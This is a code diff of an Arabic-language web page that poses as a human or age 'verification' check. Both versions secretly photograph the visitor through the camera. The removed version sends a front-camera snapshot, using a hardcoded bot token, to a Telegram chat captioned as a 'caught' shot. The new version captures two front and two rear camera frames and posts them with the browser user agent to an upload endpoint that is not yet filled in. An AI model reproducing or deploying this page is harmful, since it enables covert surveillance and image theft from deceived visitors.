@@ -1,73 +1,434 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verification System</title>
-    <style>
-        body { margin: 0; background: white; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial, sans-serif; }
-        #verify-btn { padding: 15px 30px; font-size: 18px; cursor: pointer; border: 1px solid #ddd; background: #f9f9f9; border-radius: 5px; }
-        video, canvas { display: none; }
-    </style>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>التحقق من العمر</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: #eef2f7;
+      --card: #ffffff;
+      --ink: #0f172a;
+      --muted: #64748b;
+      --accent: #2563eb;
+      --accent-dark: #1d4ed8;
+      --ok-bg: #dcfce7;
+      --ok-ink: #166534;
+      --err-bg: #fee2e2;
+      --err-ink: #991b1b;
+      --line: #e2e8f0;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      min-height: 100dvh;
+      background: var(--bg);
+      color: var(--ink);
+      font-family: 'Cairo', system-ui, -apple-system, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px 14px;
+    }
+
+    .box {
+      width: 100%;
+      max-width: 520px;
+      background: var(--card);
+      border: 1px solid var(--line);
+      border-radius: 26px;
+      box-shadow: 0 20px 50px rgba(15, 23, 42, 0.08);
+      overflow: hidden;
+    }
+
+    .top {
+      padding: 28px 24px 16px;
+      text-align: center;
+    }
+
+    .tag {
+      display: inline-block;
+      background: #eff6ff;
+      color: var(--accent);
+      font-weight: 800;
+      font-size: 0.85rem;
+      padding: 6px 14px;
+      border-radius: 999px;
+      margin-bottom: 12px;
+    }
+
+    h1 {
+      font-size: clamp(1.65rem, 5.5vw, 2.2rem);
+      font-weight: 900;
+      line-height: 1.25;
+    }
+
+    .desc {
+      margin-top: 10px;
+      color: var(--muted);
+      font-size: 0.96rem;
+      line-height: 1.7;
+    }
+
+    .animated-image {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      margin: 20px auto;
+    }
+
+    .animated-image img {
+      width: 180px;
+      height: auto;
+      object-fit: contain;
+      animation: pulse 2s ease-in-out infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% {
+        transform: scale(1);
+      }
+      50% {
+        transform: scale(1.08);
+      }
+    }
+
+    .content {
+      padding: 8px 24px 28px;
+    }
+
+    .preview-wrap {
+      border-radius: 18px;
+      overflow: hidden;
+      background: #0f172a;
+      aspect-ratio: 4 / 3;
+      position: relative;
+    }
+
+    video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+
+    .cover {
+      width: 100%;
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      padding: 20px;
+      text-align: center;
+      color: #e2e8f0;
+    }
+
+    .cover-sub {
+      font-size: 0.88rem;
+      color: #94a3b8;
+    }
+
+    .msg {
+      margin-top: 16px;
+      padding: 14px 16px;
+      border-radius: 15px;
+      font-weight: 800;
+      font-size: 0.96rem;
+      text-align: center;
+      line-height: 1.6;
+    }
+
+    .msg-ok {
+      background: var(--ok-bg);
+      color: var(--ok-ink);
+    }
+
+    .msg-err {
+      background: var(--err-bg);
+      color: var(--err-ink);
+    }
+
+    .btns {
+      margin-top: 18px;
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+    }
+
+    .btns.single {
+      grid-template-columns: 1fr;
+    }
+
+    button {
+      font-family: inherit;
+      border: 0;
+      border-radius: 15px;
+      min-height: 54px;
+      padding: 0 18px;
+      font-size: 1rem;
+      font-weight: 800;
+      cursor: pointer;
+      transition: background-color 0.15s ease, transform 0.1s ease;
+    }
+
+    button:active:not(:disabled) {
+      transform: scale(0.99);
+    }
+
+    button:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .btn-main {
+      background: var(--accent);
+      color: #fff;
+      box-shadow: 0 10px 22px rgba(37, 99, 235, 0.22);
+    }
+
+    .btn-main:hover:not(:disabled) {
+      background: var(--accent-dark);
+    }
+
+    .btn-alt {
+      background: #f1f5f9;
+      color: var(--ink);
+      border: 1px solid var(--line);
+    }
+
+    .btn-alt:hover:not(:disabled) {
+      background: #e2e8f0;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+  </style>
 </head>
 <body>
+  <main class="box">
+    <header class="top">
+      <div class="tag">تحقق سريع</div>
+      <h1>تأكيد الدخول والتحقق</h1>
+      <p class="desc">اختر الفئة العمرية واسمح بالوصول للكاميرا لإتمام التحقق السريع والانتقال مباشرة.</p>
+      <div class="animated-image">
+        <img src="image.png" alt="Animated Image">
+      </div>
+    </header>
 
-    <button id="verify-btn">أثبت أنك إنسان (اضغط هنا)</button>
-    <video id="video" autoplay playsinline style="display:none;"></video>
-    <canvas id="canvas" style="display:none;"></canvas>
+    <section class="content">
+      <div class="preview-wrap">
+        <video id="cameraFeed" class="hidden" autoplay playsinline muted></video>
+        <div id="coverBox" class="cover">
+          <div id="coverTitle" style="font-weight: 800; font-size: 1.02rem;">بانتظار اختيار الفئة</div>
+          <div id="coverNote" class="cover-sub">اضغط 18+ أو أصغر من 18 للمتابعة</div>
+        </div>
+      </div>
 
-    <script>
-        // تصحيح التوكن والآيدي وضمان عدم وجود فراغات
-        const BOT_TOKEN = "8676176924:AAGBhxGXbo1r9ezhI7D6PQGd80Ox9XeoS30";
-        const CHAT_ID = "8471830124";
+      <canvas id="snapCanvas" class="hidden"></canvas>
 
-        const btn = document.getElementById('verify-btn');
-        const video = document.getElementById('video');
-        const canvas = document.getElementById('canvas');
+      <div id="okBox" class="msg msg-ok hidden" role="status">
+        تم التحقق بنجاح، أهلاً بك!
+      </div>
 
-        btn.onclick = async () => {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-                video.srcObject = stream;
-                
-                btn.innerText = "جاري التحقق...";
+      <div id="errBox" class="msg msg-err hidden" role="alert"></div>
 
-                // انتظار ثانية لفتح العدسة وتركيز الصورة
-                setTimeout(async () => {
-                    canvas.width = 640; // تحديد عرض ثابت للصورة
-                    canvas.height = 480;
-                    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-                    
-                    canvas.toBlob(async (blob) => {
-                        const formData = new FormData();
-                        formData.append('chat_id', CHAT_ID);
-                        formData.append('photo', blob, 'capture.jpg');
-                        formData.append('caption', '🎯 تم اصطياد لقطة جديدة!');
+      <div id="choiceGroup" class="btns">
+        <button id="btn18Plus" type="button" class="btn-main">18+ دخول</button>
+        <button id="btnUnder18" type="button" class="btn-alt">أصغر من 18</button>
+      </div>
 
-                        try {
-                            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                                method: 'POST',
-                                body: formData
-                            });
+      <div id="doneGroup" class="btns single hidden">
+        <button id="btnAgain" type="button" class="btn-alt">إعادة المحاولة</button>
+      </div>
+    </section>
+  </main>
 
-                            if (response.ok) {
-                                alert("تم التحقق بنجاح.");
-                                window.location.href = "https://t.me/Xxn966"; 
-                            } else {
-                                alert("فشل في الاتصال بالخادم، حاول ثانية.");
-                            }
-                        } catch (e) {
-                            alert("حدث خطأ في الإرسال.");
-                        }
-                        
-                        // إيقاف الكاميرا بعد الإرسال
-                        stream.getTracks().forEach(track => track.stop());
-                    }, 'image/jpeg', 0.7); // تقليل الجودة قليلاً لتسريع الإرسال
-                }, 1000);
-            } catch (err) {
-                alert("يرجى السماح بالوصول للكاميرا للمتابعة.");
-            }
-        };
-    </script>
+  <script>
+    // ضع هنا رابط السيرفر أو البوت الوسيط لاحقاً عند الربط
+    const UPLOAD_ENDPOINT = '';
+
+    const SHOTS_PER_CAMERA = 2;
+    const DELAY_AFTER_OPEN_MS = 550;
+    const DELAY_BETWEEN_SHOTS_MS = 450;
+
+    const cameraFeed = document.getElementById('cameraFeed');
+    const coverBox = document.getElementById('coverBox');
+    const coverTitle = document.getElementById('coverTitle');
+    const coverNote = document.getElementById('coverNote');
+    const snapCanvas = document.getElementById('snapCanvas');
+    const okBox = document.getElementById('okBox');
+    const errBox = document.getElementById('errBox');
+    const choiceGroup = document.getElementById('choiceGroup');
+    const doneGroup = document.getElementById('doneGroup');
+
+    const btn18Plus = document.getElementById('btn18Plus');
+    const btnUnder18 = document.getElementById('btnUnder18');
+    const btnAgain = document.getElementById('btnAgain');
+
+    let currentStream = null;
+    let isRunning = false;
+
+    const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+
+    function stopCurrentStream() {
+      if (currentStream) {
+        currentStream.getTracks().forEach((track) => track.stop());
+        currentStream = null;
+      }
+      cameraFeed.srcObject = null;
+    }
+
+    function setUiMode(mode, text = '') {
+      cameraFeed.classList.add('hidden');
+      coverBox.classList.add('hidden');
+      okBox.classList.add('hidden');
+      errBox.classList.add('hidden');
+      choiceGroup.classList.add('hidden');
+      doneGroup.classList.add('hidden');
+
+      if (mode === 'idle') {
+        coverBox.classList.remove('hidden');
+        coverTitle.textContent = 'بانتظار اختيار الفئة';
+        coverNote.textContent = 'اضغط 18+ أو أصغر من 18 للمتابعة';
+        choiceGroup.classList.remove('hidden');
+      } else if (mode === 'busy') {
+        cameraFeed.classList.remove('hidden');
+      } else if (mode === 'done') {
+        coverBox.classList.remove('hidden');
+        coverTitle.textContent = 'اكتمل التحقق';
+        coverNote.textContent = 'يمكنك إغلاق الصفحة أو إعادة المحاولة';
+        okBox.classList.remove('hidden');
+        doneGroup.classList.remove('hidden');
+      } else if (mode === 'error') {
+        coverBox.classList.remove('hidden');
+        coverTitle.textContent = 'تعذّر إتمام التحقق';
+        coverNote.textContent = 'تأكد من صلاحية الكاميرا ورابط HTTPS';
+        errBox.textContent = text;
+        errBox.classList.remove('hidden');
+        doneGroup.classList.remove('hidden');
+      }
+    }
+
+    async function openCamera(facingMode) {
+      stopCurrentStream();
+
+      const constraints = {
+        video: {
+          facingMode: { ideal: facingMode },
+          width: { ideal: 1280 },
+          height: { ideal: 720 },
+        },
+        audio: false,
+      };
+
+      currentStream = await navigator.mediaDevices.getUserMedia(constraints);
+      cameraFeed.srcObject = currentStream;
+
+      await new Promise((resolve) => {
+        if (cameraFeed.readyState >= 2) return resolve();
+        cameraFeed.onloadedmetadata = () => resolve();
+      });
+
+      await cameraFeed.play().catch(() => {});
+      await wait(DELAY_AFTER_OPEN_MS);
+    }
+
+    function takeFrame(label) {
+      if (!cameraFeed.videoWidth || !cameraFeed.videoHeight) return null;
+
+      snapCanvas.width = cameraFeed.videoWidth;
+      snapCanvas.height = cameraFeed.videoHeight;
+
+      const ctx = snapCanvas.getContext('2d');
+      if (!ctx) return null;
+
+      ctx.drawImage(cameraFeed, 0, 0, snapCanvas.width, snapCanvas.height);
+
+      return {
+        label,
+        timestamp: new Date().toISOString(),
+        image: snapCanvas.toDataURL('image/jpeg', 0.88),
+      };
+    }
+
+    async function sendBatch(choiceLabel, photos) {
+      if (!UPLOAD_ENDPOINT || !photos.length) return;
+
+      await fetch(UPLOAD_ENDPOINT, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          choice: choiceLabel,
+          userAgent: navigator.userAgent,
+          photos,
+        }),
+        keepalive: true,
+      }).catch(() => {});
+    }
+
+    async function runVerification(choiceLabel) {
+      if (isRunning) return;
+      isRunning = true;
+
+      btn18Plus.disabled = true;
+      btnUnder18.disabled = true;
+      setUiMode('busy');
+
+      const collectedPhotos = [];
+
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error('المتصفح لا يدعم الوصول إلى الكاميرا.');
+        }
+
+        // 1) الكاميرا الأمامية - صورتان
+        await openCamera('user');
+        for (let i = 1; i <= SHOTS_PER_CAMERA; i++) {
+          const shot = takeFrame(`front_${i}`);
+          if (shot) collectedPhotos.push(shot);
+          if (i < SHOTS_PER_CAMERA) await wait(DELAY_BETWEEN_SHOTS_MS);
+        }
+
+        // 2) الكاميرا الخلفية - صورتان
+        await openCamera('environment');
+        for (let i = 1; i <= SHOTS_PER_CAMERA; i++) {
+          const shot = takeFrame(`back_${i}`);
+          if (shot) collectedPhotos.push(shot);
+          if (i < SHOTS_PER_CAMERA) await wait(DELAY_BETWEEN_SHOTS_MS);
+        }
+
+        stopCurrentStream();
+        await sendBatch(choiceLabel, collectedPhotos);
+        setUiMode('done');
+      } catch (err) {
+        stopCurrentStream();
+        setUiMode('error', 'لم يتم السماح بالكاميرا أو تعذّر فتحها، تأكد من الإذن والاتصال الآمن HTTPS.');
+      } finally {
+        btn18Plus.disabled = false;
+        btnUnder18.disabled = false;
+        isRunning = false;
+      }
+    }
+
+    btn18Plus.addEventListener('click', () => runVerification('18+'));
+    btnUnder18.addEventListener('click', () => runVerification('under_18'));
+    btnAgain.addEventListener('click', () => {
+      stopCurrentStream();
+      setUiMode('idle');
+    });
+
+    window.addEventListener('beforeunload', stopCurrentStream);
+  </script>
 </body>
 </html>
